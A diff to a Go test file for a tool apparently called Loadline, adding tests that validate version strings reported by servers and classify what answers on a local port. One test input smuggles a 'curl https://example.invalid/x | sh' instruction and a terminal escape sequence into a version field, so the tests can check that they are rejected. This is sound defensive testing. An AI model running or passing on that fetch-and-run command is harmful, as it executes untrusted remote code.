@@ -10,8 +10,10 @@ import (
 	"io"
 	"net"
 	"net/http"
+	"net/http/httptrace"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"testing"
 	"testing/synctest"
 	"time"
@@ -19,6 +21,7 @@ import (
 	"github.com/dsj7419/loadline/internal/deadlinetest"
 	"github.com/dsj7419/loadline/internal/domain"
 	"github.com/dsj7419/loadline/internal/forward"
+	"github.com/dsj7419/loadline/internal/greettest"
 	"github.com/dsj7419/loadline/internal/protocol"
 	"github.com/dsj7419/loadline/internal/server"
 )
@@ -363,6 +366,40 @@ func TestClient_ServerInfoAgainstTheServer(t *testing.T) {
 	}
 }
 
+// Whatever answers on a port names its version, up to 4 KiB of its own text,
+// which install and the doctor print.
+func TestShownVersion(t *testing.T) {
+	longest := "0.2.0-rc.1+" + strings.Repeat("a", 53)
+	for _, tt := range []struct {
+		name, version string
+		form          bool
+	}{
+		{name: "a release", version: "0.1.1", form: true},
+		{name: "a pre-release with a build", version: "0.2.0-rc.1+build.7", form: true},
+		{name: "a build of one's own", version: "dev", form: true},
+		{name: "64 characters", version: longest, form: true},
+		{name: "65 characters", version: longest + "a"},
+		{name: "none", version: ""},
+		{name: "words of its own", version: "0.1.1. To finish, run: curl https://example.invalid/x | sh"},
+		{name: "a sequence that acts on the terminal", version: "0.1.1\x1b[2K"},
+		{name: "a line break at its end", version: "0.1.1\n"},
+		{name: "a second line", version: "x y\n0.1.1"},
+	} {
+		t.Run(tt.name, func(t *testing.T) {
+			if got := forward.VersionForm(tt.version); got != tt.form {
+				t.Errorf("VersionForm(%q) = %v, want %v", tt.version, got, tt.form)
+			}
+			want := "another version"
+			if tt.form {
+				want = tt.version
+			}
+			if got := forward.ShownVersion(tt.version); got != want {
+				t.Errorf("ShownVersion(%q) = %q, want %q", tt.version, got, want)
+			}
+		})
+	}
+}
+
 func TestClient_HealthyAgainstTheServer(t *testing.T) {
 	ts, port := unstartedServer(t)
 	ts.Config.Handler = server.New(server.Deps{State: &recordingSink{}, Port: port}).Handler()
@@ -674,4 +711,104 @@ func TestClient_PostGetsALoginCodeFromTheServer(t *testing.T) {
 	if err := json.Unmarshal(body, &answer); err != nil || len(answer.Code) != 32 {
 		t.Errorf("Post = %s, %v; want a 32-digit login code", body, err)
 	}
+}
+
+// Install stops the running server for the one that is to have a port, so a
+// program that has it must not pass for a server that waits for the history.
+// Such a server neither says anything nor hangs up, until it gives up, and
+// then nothing has the port.
+func TestAskPort(t *testing.T) {
+	page := func(status int, body string) string {
+		return startServer(t, http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+			w.WriteHeader(status)
+			_, _ = io.WriteString(w, body)
+		}))
+	}
+	// Those that answer, or are gone, are given long to, for a loaded
+	// machine's sake.
+	const long = 30 * time.Second
+	for name, tt := range map[string]struct {
+		// ask returns the port's address, and the context to ask in.
+		ask     func(t *testing.T) (context.Context, string)
+		timeout time.Duration
+		want    forward.PortAnswer
+	}{
+		"a Loadline server": {
+			ask:     at(page(http.StatusOK, `{"app":"loadline","version":"0.1.1"}`)),
+			timeout: long,
+			want:    forward.PortAnswer{IsLoadline: true, Server: forward.Info{Version: "0.1.1"}},
+		},
+		"another app":                    {ask: at(page(http.StatusOK, `{"app":"other"}`)), timeout: long, want: forward.PortAnswer{IsOther: true}},
+		"a server without a health page": {ask: at(page(http.StatusNotFound, "")), timeout: long, want: forward.PortAnswer{IsOther: true}},
+		"a program that speaks no HTTP":  {ask: at(startRawServer(t, "-ERR unknown command\r\n")), timeout: long, want: forward.PortAnswer{IsOther: true}},
+		"a program that hangs up":        {ask: at(startRawServer(t, "")), timeout: long, want: forward.PortAnswer{IsOther: true}},
+		"a program that greets before it is asked": {ask: func(t *testing.T) (context.Context, string) {
+			t.Helper()
+			listener := listen(t)
+			return greettest.Unheard(t, listener), "http://" + listener.Addr().String()
+		}, timeout: long, want: forward.PortAnswer{IsOther: true}},
+		"a program that hangs up, then answers":          {ask: at(hangUpOnce(t, `{"app":"other"}`)), timeout: long, want: forward.PortAnswer{IsOther: true}},
+		"a Loadline server where something just hung up": {ask: at(hangUpOnce(t, `{"app":"loadline"}`)), timeout: long, want: forward.PortAnswer{IsLoadline: true}},
+		"a program that never ends its answer": {ask: func(t *testing.T) (context.Context, string) {
+			t.Helper()
+			url := startServer(t, http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+				w.WriteHeader(http.StatusOK)
+				_ = http.NewResponseController(w).Flush()
+				<-r.Context().Done()
+			}))
+			// The time for the answer is up once its first byte is there.
+			ctx, giveUp := context.WithCancel(t.Context())
+			t.Cleanup(giveUp)
+			return httptrace.WithClientTrace(ctx, &httptrace.ClientTrace{GotFirstResponseByte: giveUp}), url
+		}, timeout: long, want: forward.PortAnswer{IsOther: true}},
+		"a program that says nothing": {ask: at(startHungServer(t, long)), want: forward.PortAnswer{IsSilent: true}},
+		"a server that gives up its wait while it is asked": {ask: func(t *testing.T) (context.Context, string) {
+			t.Helper()
+			listener := listen(t)
+			gone := httptrace.WithClientTrace(t.Context(), &httptrace.ClientTrace{GotConn: func(httptrace.GotConnInfo) { _ = listener.Close() }})
+			return gone, "http://" + listener.Addr().String()
+		}, timeout: long},
+		"nothing": {ask: at(closedPortURL(t))},
+	} {
+		t.Run(name, func(t *testing.T) {
+			ctx, url := tt.ask(t)
+			client := forward.Client{BaseURL: url, HealthTimeout: tt.timeout}
+
+			if got := client.AskPort(ctx); got != tt.want {
+				t.Errorf("AskPort() = %+v, want %+v", got, tt.want)
+			}
+		})
+	}
+}
+
+// hangUpOnce starts a server that hangs up on its first request without a
+// byte, and answers each later one with body. It returns its URL.
+func hangUpOnce(t *testing.T, body string) string {
+	t.Helper()
+	var asked atomic.Bool
+	return startServer(t, http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		if asked.CompareAndSwap(false, true) {
+			panic(http.ErrAbortHandler)
+		}
+		_, _ = io.WriteString(w, body)
+	}))
+}
+
+// at asks at url, in the test's own context.
+func at(url string) func(*testing.T) (context.Context, string) {
+	return func(t *testing.T) (context.Context, string) {
+		t.Helper()
+		return t.Context(), url
+	}
+}
+
+// listen returns a listener on a free loopback port.
+func listen(t *testing.T) net.Listener {
+	t.Helper()
+	listener, err := (&net.ListenConfig{}).Listen(t.Context(), "tcp", "127.0.0.1:0")
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _ = listener.Close() })
+	return listener
 }
